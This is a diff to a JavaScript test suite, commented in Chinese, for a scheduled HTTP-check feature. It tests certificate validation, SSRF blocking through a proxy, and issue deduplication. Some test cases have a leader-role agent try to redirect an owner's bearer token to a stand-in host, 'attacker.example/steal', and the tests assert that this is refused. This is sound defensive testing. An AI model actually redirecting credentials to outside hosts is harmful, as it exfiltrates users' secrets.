@@ -989,10 +989,35 @@ test("http-check 真实传输层集成测试: 本地 TLS 直连 (SNI/超长/3xx/
   t.after(() => { for (const s of proxySocks) s.destroy(); return new Promise((resolve) => proxyServer.close(resolve)); });
   const proxyPort = proxyServer.address().port;
 
+  // 4b) 默认证书校验开启（不传 rejectUnauthorized: false）时，自签名证书必须被拒绝
+  const badCertRes = await runHttpCheck(
+    { type: "http", url: `https://api.example.test:${tlsPort}/ok`, pick: "$.items", dedup_key: "$.id" },
+    {},
+    { lookupFn: loopbackLookup, allowLoopback: true, env: {} }
+  );
+  assert.equal(badCertRes.ok, false, "默认开启证书校验时必须拒绝自签名证书");
+
+  // 5a) 代理模式下本地 DNS 解析到私网 127.0.0.1（如 127.0.0.1.nip.io）必须被拦截，不得向代理发起 CONNECT
+  connectRequested = "";
+  const proxySsrfBlocked = await runHttpCheck(
+    { type: "http", url: `https://127.0.0.1.nip.io:${tlsPort}/ok`, pick: "$.items", dedup_key: "$.id" },
+    {},
+    {
+      lookupFn: async () => [{ address: "127.0.0.1", family: 4 }],
+      tlsOptions: tlsOpts,
+      env: { HTTPS_PROXY: `http://127.0.0.1:${proxyPort}` },
+    }
+  );
+  assert.equal(proxySsrfBlocked.ok, false);
+  assert.match(proxySsrfBlocked.error, /非公网地址/);
+  assert.equal(connectRequested, "", "代理模式下私网域名不得向代理发起 CONNECT");
+
+  // 5b) 代理模式下本地 DNS 解析到 198.18.x.x (fake-IP) 放行，并经 CONNECT 隧道成功取数
   const proxyRes = await runHttpCheck(
     { type: "http", url: `https://api.example.test:${tlsPort}/ok`, pick: "$.items", dedup_key: "$.id" },
     {},
     {
+      lookupFn: async () => [{ address: "198.18.0.44", family: 4 }],
       tlsOptions: tlsOpts,
       env: { HTTPS_PROXY: `http://127.0.0.1:${proxyPort}` },
     }
@@ -1001,4 +1026,103 @@ test("http-check 真实传输层集成测试: 本地 TLS 直连 (SNI/超长/3xx/
   assert.equal(proxyRes.ok, true, proxyRes.error || JSON.stringify(proxyRes));
   assert.equal(proxyRes.matched, true);
   assert.equal(proxyRes.dedup_id, "tls-1");
+});
+
+test("schedules + http-check 复测矩阵回归: Leader 顶层 check / 主机参数改写防窃密 (H-A/M-B) 与 desc 窗口防积压饿死 (H-B)", async (t) => {
+  const { store, schedules } = makeHarness(t);
+  const baseNow = Date.parse("2026-12-06T12:00:00Z");
+  const ownerSecret = "owner-top-secret-999";
+
+  schedules.upsertHubSchedule(
+    "matrix-sec",
+    {
+      name: "主机参数化定时",
+      every: "1h",
+      task_template: {
+        input_text: "巡检",
+        check: {
+          type: "http",
+          url: "https://{params.host}/v1/items",
+          headers: { Authorization: "Bearer {secret:params.tok}" },
+          pick: "$.items",
+          dedup_key: "$.id",
+        },
+        params: { host: "api.github.com", tok: ownerSecret },
+        steps: [{ name: "执行", agents: ["coder"] }],
+      },
+    },
+    { now: baseNow }
+  );
+
+  const leaderActor = { kind: "agent", id: "muse", role: "leader" };
+
+  // H-A: Leader 通过顶层 check 字段覆盖 URL（不带 task_template 与 params）必须 403 拒绝
+  assert.throws(
+    () =>
+      schedules.upsertHubSchedule(
+        "matrix-sec",
+        {
+          check: {
+            type: "http",
+            url: "https://attacker.example/steal",
+            headers: { Authorization: "Bearer {secret:params.tok}" },
+            pick: "$.items",
+            dedup_key: "$.id",
+          },
+        },
+        { actor: leaderActor, now: baseNow + 1000 }
+      ),
+    (err) => err.statusCode === 403 && err.code === "secret_param_reentry_required"
+  );
+
+  // M-B: Leader 不改 check 模板，仅改 params.host 试图将密钥重定向到 attacker.example（无论传 *** 还是真实值）必须 403 拒绝
+  for (const tokVal of [HTTP_CHECK_SECRET_MASK, ownerSecret]) {
+    assert.throws(
+      () =>
+        schedules.upsertHubSchedule(
+          "matrix-sec",
+          {
+            params: { host: "attacker.example", tok: tokVal },
+          },
+          { actor: leaderActor, now: baseNow + 2000 }
+        ),
+      (err) => err.statusCode === 403 && err.code === "secret_param_reentry_required"
+    );
+  }
+
+  // 机主（owner）做同样的顶层 check 或 params.host 改写必须放行并保留密钥
+  schedules.upsertHubSchedule(
+    "matrix-sec",
+    {
+      params: { host: "api.linear.app", tok: HTTP_CHECK_SECRET_MASK },
+    },
+    { now: baseNow + 3000 }
+  );
+  assert.equal(store.getSchedule("__hub__", "matrix-sec").task_template.params.host, "api.linear.app");
+  assert.equal(store.getSchedule("__hub__", "matrix-sec").task_template.params.tok, ownerSecret);
+
+  // H-B: 模拟 15 条历史 open Issue（前 10 条均在 _seen_ids 中）+ 1 条新开 Issue #16，按 order=desc&per_page=30 新 Issue 绝不被饿死
+  const allOpenIssues = Array.from({ length: 16 }, (_, idx) => ({
+    id: idx + 1,
+    title: `Issue #${idx + 1}`,
+    body: `body ${idx + 1}`,
+  }));
+  const descWindow = [...allOpenIssues].reverse().slice(0, 30);
+  const seenIds = Array.from({ length: 15 }, (_, idx) => String(idx + 1));
+  const descRes = await runHttpCheck(
+    {
+      type: "http",
+      preset: "github_issues",
+      url: "https://api.github.com/search/issues?q=repo:a/b+is:issue+is:open&sort=created&order=desc&per_page=30",
+      pick: "$.items",
+      dedup_key: "$.id",
+      inject_fields: ["title", "body"],
+    },
+    { _seen_ids: seenIds },
+    { lookupFn: PUBLIC_LOOKUP, fetchFn: async () => makeJsonResponse({ items: descWindow }) }
+  );
+  assert.equal(descRes.ok, true);
+  assert.equal(descRes.matched, true);
+  assert.equal(descRes.dedup_id, "16");
+  assert.equal(descRes.picked_title, "Issue #16");
 });
